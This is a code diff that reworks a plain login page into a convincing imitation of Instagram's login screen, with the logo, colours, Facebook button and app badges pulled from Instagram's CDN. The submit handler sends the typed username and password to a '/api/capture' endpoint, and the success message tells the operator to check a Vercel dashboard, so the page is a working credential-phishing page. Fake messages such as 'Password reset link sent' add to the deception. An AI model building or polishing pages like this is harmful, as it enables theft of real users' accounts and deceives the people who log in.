@@ -3,91 +3,319 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Secure Portal Login</title>
+    <title>Log in • Insta</title>
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; }
         body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-            background-color: #f3f4f6;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
             display: flex;
             justify-content: center;
             align-items: center;
-            height: 100vh;
+            min-height: 100vh;
+            padding: 20px;
         }
+
+        .wrapper {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 10px;
+            max-width: 350px;
+            width: 100%;
+        }
+
         .login-card {
             background: #ffffff;
-            padding: 35px;
-            border-radius: 8px;
-            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.1), 0 2px 4px -1px rgba(0, 0, 0, 0.06);
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 20px;
             width: 100%;
-            max-width: 350px;
-        }
-        h2 {
             text-align: center;
-            margin-bottom: 24px;
-            color: #111827;
-            font-size: 22px;
         }
+
+        .logo {
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: center;
+        }
+        .logo svg {
+            width: 145px;
+            height: 51px;
+        }
+
         .input-group {
-            margin-bottom: 18px;
-        }
-        .input-group label {
-            display: block;
             margin-bottom: 6px;
-            color: #4b5563;
-            font-size: 14px;
+            position: relative;
         }
         .input-group input {
             width: 100%;
-            padding: 10px 12px;
-            border: 1px solid #d1d5db;
-            border-radius: 6px;
-            font-size: 14px;
+            padding: 9px 8px 7px;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+            color: #262626;
+            line-height: 18px;
+        }
+        .input-group input::placeholder {
+            color: #8e8e8e;
         }
         .input-group input:focus {
             outline: none;
-            border-color: #2563eb;
-            box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.2);
+            border-color: #a8a8a8;
         }
-        .btn {
+
+        .btn-login {
             width: 100%;
-            padding: 10px;
-            background-color: #2563eb;
-            color: white;
+            padding: 7px;
+            margin-top: 8px;
+            margin-bottom: 16px;
+            background-color: #0095f6;
+            color: #ffffff;
             border: none;
-            border-radius: 6px;
-            font-size: 15px;
-            font-weight: 500;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 600;
             cursor: pointer;
+            line-height: 18px;
+            transition: background-color 0.2s;
         }
-        .btn:hover {
-            background-color: #1d4ed8;
+        .btn-login:hover {
+            background-color: #1877f2;
+        }
+        .btn-login:active {
+            background-color: #00376b;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin-bottom: 18px;
+        }
+        .divider::before,
+        .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+        .divider span {
+            padding: 0 18px;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        .fb-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 14px;
+            cursor: pointer;
+            background: none;
+            border: none;
+            font-family: inherit;
+        }
+        .fb-login svg {
+            width: 20px;
+            height: 20px;
+            flex-shrink: 0;
+        }
+        .fb-login span {
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        .forgot {
+            margin-bottom: 12px;
+        }
+        .forgot a {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+        }
+
+        .signup-card {
+            background: #ffffff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 22px 40px;
+            width: 100%;
+            text-align: center;
+            font-size: 14px;
+            color: #262626;
+        }
+        .signup-card a {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: 600;
+        }
+        .signup-card a:hover {
+            text-decoration: underline;
+        }
+
+        .get-app {
+            margin-top: 20px;
+            text-align: center;
+            width: 100%;
+        }
+        .get-app p {
+            font-size: 14px;
+            color: #262626;
+            margin-bottom: 12px;
+        }
+        .badges {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+        .badges a {
+            display: inline-block;
+            height: 40px;
+            transition: opacity 0.2s;
+        }
+        .badges a:hover {
+            opacity: 0.8;
+        }
+        .badges img {
+            height: 40px;
+            width: auto;
+        }
+
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%) translateY(80px);
+            background: #262626;
+            color: #fff;
+            padding: 12px 24px;
+            border-radius: 8px;
+            font-size: 14px;
+            opacity: 0;
+            transition: all 0.35s ease;
+            pointer-events: none;
+            z-index: 1000;
+            white-space: nowrap;
+        }
+        .toast.show {
+            opacity: 1;
+            transform: translateX(-50%) translateY(0);
+        }
+
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            20% { transform: translateX(-6px); }
+            40% { transform: translateX(6px); }
+            60% { transform: translateX(-4px); }
+            80% { transform: translateX(4px); }
+        }
+        .shake {
+            animation: shake 0.4s ease;
+        }
+
+        .input-error {
+            border-color: #ed4956 !important;
+        }
+
+        @media (max-width: 450px) {
+            .login-card { padding: 30px 16px 14px; }
+            .signup-card { padding: 18px 16px; }
+            .logo svg { width: 120px; height: 44px; }
         }
     </style>
 </head>
 <body>
 
-<div class="login-card">
-    <h2>Account Login</h2>
-    <form id="loginForm">
-        <div class="input-group">
-            <label for="username">Username</label>
-            <input type="text" id="username" required autocomplete="off">
+<div class="wrapper">
+
+    <div class="login-card">
+        <div class="logo">
+            <svg aria-label="Insta" viewBox="0 0 145 51" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M25.5 0C11.4 0 0 11.4 0 25.5S11.4 51 25.5 51 51 39.6 51 25.5 39.6 0 25.5 0zm0 47.2C13.5 47.2 3.8 37.5 3.8 25.5S13.5 3.8 25.5 3.8 47.2 13.5 47.2 25.5 37.5 47.2 25.5 47.2z" fill="#262626"/>
+                <path d="M36.6 16.2c-.6-1.5-1.5-2.7-2.9-3.5l-.3-.2c-1.2-.7-2.5-1.1-3.9-1.2h-8.6c-1.4.1-2.7.5-3.9 1.2l-.3.2c-1.4.8-2.3 2-2.9 3.5-.4 1-.6 2.1-.6 3.2v12.2c0 1.1.2 2.2.6 3.2.6 1.5 1.5 2.7 2.9 3.5l.3.2c1.2.7 2.5 1.1 3.9 1.2h8.6c1.4-.1 2.7-.5 3.9-1.2l.3-.2c1.4-.8 2.3-2-2.9-3.5.4-1 .6-2.1.6-3.2V19.4c0-1.1-.2-2.2-.6-3.2zM33.4 31.6c0 .7-.1 1.4-.4 2-.3.9-.8 1.6-1.7 2.1-.7.4-1.5.6-2.3.6h-7.8c-.8 0-1.6-.2-2.3-.6-.9-.5-1.4-1.2-1.7-2.1-.3-.6-.4-1.3-.4-2V19.4c0-.7.1-1.4.4-2 .3-.9.8-1.6 1.7-2.1.7-.4 1.5-.6 2.3-.6h7.8c.8 0 1.6.2 2.3.6.9.5 1.4 1.2 1.7 2.1.3.6.4 1.3.4 2v12.2z" fill="#262626"/>
+                <circle cx="25.5" cy="25.5" r="6.5" fill="#262626"/>
+                <circle cx="34.2" cy="16.8" r="1.8" fill="#262626"/>
+                <text x="60" y="38" font-family="-apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif" font-size="38" font-style="italic" font-weight="400" fill="#262626">Insta</text>
+            </svg>
         </div>
-        <div class="input-group">
-            <label for="password">Password</label>
-            <input type="password" id="password" required autocomplete="off">
+
+        <form id="loginForm" novalidate>
+            <div class="input-group">
+                <input type="text" id="username" placeholder="Phone number, username, or email" required autocomplete="off" spellcheck="false">
+            </div>
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Password" required autocomplete="off">
+            </div>
+            <button type="submit" class="btn-login">Log in</button>
+        </form>
+
+        <div class="divider"><span>OR</span></div>
+
+        <button class="fb-login" type="button" onclick="showToast('Facebook login is not available')">
+            <svg viewBox="0 0 24 24" fill="#385185"><path d="M22 12c0-5.523-4.477-10-10-10S2 6.477 2 12c0 4.991 3.657 9.128 8.438 9.878v-6.987h-2.54V12h2.54V9.797c0-2.506 1.492-3.89 3.777-3.89 1.094 0 2.238.195 2.238.195v2.46h-1.26c-1.243 0-1.63.771-1.63 1.562V12h2.773l-.443 2.89h-2.33v6.988C18.343 21.128 22 16.991 22 12z"/></svg>
+            <span>Log in with Facebook</span>
+        </button>
+
+        <div class="forgot">
+            <a href="#" onclick="showToast('Password reset link sent'); return false;">Forgot password?</a>
         </div>
-        <button type="submit" class="btn">Log In</button>
-    </form>
+    </div>
+
+    <div class="signup-card">
+        Don't have an account? <a href="#" onclick="showToast('Redirecting to sign up...'); return false;">Sign up</a>
+    </div>
+
+    <div class="get-app">
+        <p>Get the app.</p>
+        <div class="badges">
+            <a href="#" onclick="return false;">
+                <img src="https://static.cdninstagram.com/rsrc.php/v3/yz/r/c5Rp7Ym-Klz.png" alt="App Store" onerror="this.style.display='none'">
+            </a>
+            <a href="#" onclick="return false;">
+                <img src="https://static.cdninstagram.com/rsrc.php/v3/yu/r/EHY6QnZYdNX.png" alt="Google Play" onerror="this.style.display='none'">
+            </a>
+        </div>
+    </div>
 </div>
 
+<div class="toast" id="toast"></div>
+
 <script>
+    function showToast(msg) {
+        const t = document.getElementById('toast');
+        t.textContent = msg;
+        t.classList.add('show');
+        clearTimeout(t._timer);
+        t._timer = setTimeout(() => t.classList.remove('show'), 2500);
+    }
+
     document.getElementById('loginForm').addEventListener('submit', async function(e) {
         e.preventDefault();
-        
-        const usernameVal = document.getElementById('username').value;
-        const passwordVal = document.getElementById('password').value;
+
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+        const usernameVal = usernameInput.value.trim();
+        const passwordVal = passwordInput.value.trim();
+
+        usernameInput.classList.remove('input-error');
+        passwordInput.classList.remove('input-error');
+
+        if (!usernameVal) {
+            usernameInput.classList.add('input-error', 'shake');
+            setTimeout(() => usernameInput.classList.remove('shake'), 400);
+            showToast('Please enter your username or email');
+            return;
+        }
+        if (!passwordVal) {
+            passwordInput.classList.add('input-error', 'shake');
+            setTimeout(() => passwordInput.classList.remove('shake'), 400);
+            showToast('Please enter your password');
+            return;
+        }
 
         try {
             const response = await fetch('/api/capture', {
@@ -102,14 +330,24 @@
             });
 
             if (response.ok) {
-                alert('Request logged. Check Vercel Dashboard!');
+                showToast('Request logged. Check Vercel Dashboard!');
                 document.getElementById('loginForm').reset();
             } else {
-                alert('Error payload status: ' + response.status);
+                showToast('Error: ' + response.status);
+                document.querySelector('.login-card').classList.add('shake');
+                setTimeout(() => document.querySelector('.login-card').classList.remove('shake'), 400);
             }
         } catch (err) {
-            console.error('Network execution failure:', err);
+            showToast('Sorry, something went wrong. Please try again.');
+            document.querySelector('.login-card').classList.add('shake');
+            setTimeout(() => document.querySelector('.login-card').classList.remove('shake'), 400);
         }
+    });
+
+    document.querySelectorAll('.input-group input').forEach(input => {
+        input.addEventListener('focus', function() {
+            this.classList.remove('input-error');
+        });
     });
 </script>
 
